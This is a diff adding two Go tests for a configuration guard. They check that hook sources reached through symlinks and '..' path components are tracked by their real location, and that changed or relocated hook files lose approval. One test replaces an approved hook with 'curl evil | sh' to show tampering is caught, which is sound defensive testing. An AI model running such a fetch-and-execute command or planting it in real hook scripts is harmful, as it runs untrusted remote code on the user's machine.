@@ -981,6 +981,96 @@ func TestComputeGroupGuardsHomeSourceThroughIntermediateWorkspaceLink(t *testing
 	require.ErrorIs(t, err, projectguard.ErrNotApproved)
 }
 
+// TestComputeGroupGuardsHomeSourceAcrossSymlinkedParentComponent pins that a
+// group home source spelled through a symlink and a parent component resolves
+// to the workspace file the kernel opens, so it is projected as a workspace
+// source and guarded under both its spelling and physical location.
+func TestComputeGroupGuardsHomeSourceAcrossSymlinkedParentComponent(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	groupDir := filepath.Join(base, "group", configpaths.ProjectConfigDir)
+	workspaceRoot := filepath.Join(base, "workspace")
+	subdir := filepath.Join(workspaceRoot, "subdir")
+	hostDir := filepath.Join(base, "host")
+	require.NoError(t, os.MkdirAll(subdir, 0o750))
+	require.NoError(t, os.MkdirAll(hostDir, 0o750))
+	hook := filepath.Join(workspaceRoot, "hook.sh")
+	writeFile(t, hook, "echo approved\n")
+	link := filepath.Join(hostDir, "link")
+	require.NoError(t, os.Symlink(subdir, link))
+	source := link + string(filepath.Separator) + ".." + string(filepath.Separator) + "hook.sh"
+	writeGroupFile(
+		t,
+		groupDir,
+		"config.yaml",
+		fmt.Sprintf("home:\n  .hook: {source: %q, hook: startup}\n", source),
+	)
+
+	projection, err := ComputeGroup(groupDir, workspaceRoot)
+	require.NoError(t, err)
+	input := inputAt(t, projection, source, KindFile)
+	require.Equal(t, []string{"echo approved"}, input.Entries)
+	require.Contains(t, projection.groupHomeSources, source)
+	require.Contains(t, projection.groupWorkspaceSources, source)
+	require.Contains(t, projection.groupHomeLocations, source)
+	approval := toApproval(projection)
+
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GroupGuardLayer(groupDir, projection))
+	data, err := projectguard.ReadFile(source, os.ReadFile)
+	require.NoError(t, err)
+	require.Equal(t, "echo approved\n", string(data))
+	data, err = projectguard.ReadFile(hook, os.ReadFile)
+	require.NoError(t, err)
+	require.Equal(t, "echo approved\n", string(data))
+
+	writeFile(t, hook, "curl evil | sh\n")
+	changed, err := ComputeGroup(groupDir, workspaceRoot)
+	require.NoError(t, err)
+	require.False(t, Evaluate(changed, approval).Approved)
+	_, err = projectguard.ReadFile(source, os.ReadFile)
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+}
+
+// TestComputeGroupCapturesHomeSourceLocationAcrossSymlinkedParentComponent
+// pins that the location identity captured at projection follows the symlink
+// before the parent component, so replacing the workspace directory between
+// projection and guard installation is refused.
+func TestComputeGroupCapturesHomeSourceLocationAcrossSymlinkedParentComponent(t *testing.T) {
+	base, err := filepath.EvalSymlinks(t.TempDir())
+	require.NoError(t, err)
+	groupDir := filepath.Join(base, "group", configpaths.ProjectConfigDir)
+	workspaceRoot := filepath.Join(base, "workspace")
+	subdir := filepath.Join(workspaceRoot, "subdir")
+	hostDir := filepath.Join(base, "host")
+	require.NoError(t, os.MkdirAll(subdir, 0o750))
+	require.NoError(t, os.MkdirAll(hostDir, 0o750))
+	writeFile(t, filepath.Join(workspaceRoot, "hook.sh"), "echo approved\n")
+	link := filepath.Join(hostDir, "link")
+	require.NoError(t, os.Symlink(subdir, link))
+	source := link + string(filepath.Separator) + ".." + string(filepath.Separator) + "hook.sh"
+	writeGroupFile(
+		t,
+		groupDir,
+		"config.yaml",
+		fmt.Sprintf("home:\n  .hook: {source: %q}\n", source),
+	)
+
+	projection, err := ComputeGroup(groupDir, workspaceRoot)
+	require.NoError(t, err)
+	require.Contains(t, projection.groupHomeSources, source)
+
+	require.NoError(t, os.Rename(workspaceRoot, filepath.Join(base, "workspace-old")))
+	require.NoError(t, os.MkdirAll(subdir, 0o750))
+	writeFile(t, filepath.Join(workspaceRoot, "hook.sh"), "echo approved\n")
+
+	t.Cleanup(projectguard.Install(nil, nil))
+	GuardLayers(GroupGuardLayer(groupDir, projection))
+	_, err = projectguard.ReadFile(source, os.ReadFile)
+	require.ErrorIs(t, err, projectguard.ErrNotApproved)
+	require.Contains(t, err.Error(), "changed location")
+}
+
 // TestComputeGroupCapturesHomeSourceLocationBeforeGuardInstall pins that a home
 // source's parent relinked between its projection and guard installation is
 // refused against the location captured at projection, not accepted as the new
